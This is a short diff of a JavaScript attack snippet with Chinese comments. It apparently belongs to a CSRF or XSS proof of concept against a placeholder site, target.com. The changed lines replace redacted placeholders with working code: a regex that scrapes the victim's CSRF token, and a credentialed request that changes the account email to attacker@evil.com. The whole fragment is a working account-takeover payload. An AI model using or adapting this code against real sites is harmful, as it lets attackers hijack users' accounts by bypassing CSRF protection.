@@ -12,12 +12,12 @@
 fetch('https://target.com/profile', {credentials:'include'})
   .then(r => r.text()).then(t => {
     // 提取meta csrf-token 或响应中的token
-    var token = <REDACTED>"csrf-token" content="([^"]+)"/)[1];
+    var token = t.match(/name="csrf-token" content="([^"]+)"/)[1];
     // 发送带token的请求
     fetch('https://target.com/api/change-email', {
       method:'POST', credentials:'include',
       headers:{'Content-Type':'application/json','X-CSRF-Token':token},
-      body: JSON.stringify({email:'<EMAIL-REDACTED>'})
+      body: JSON.stringify({email:'attacker@evil.com'})
     });
   });
 ```
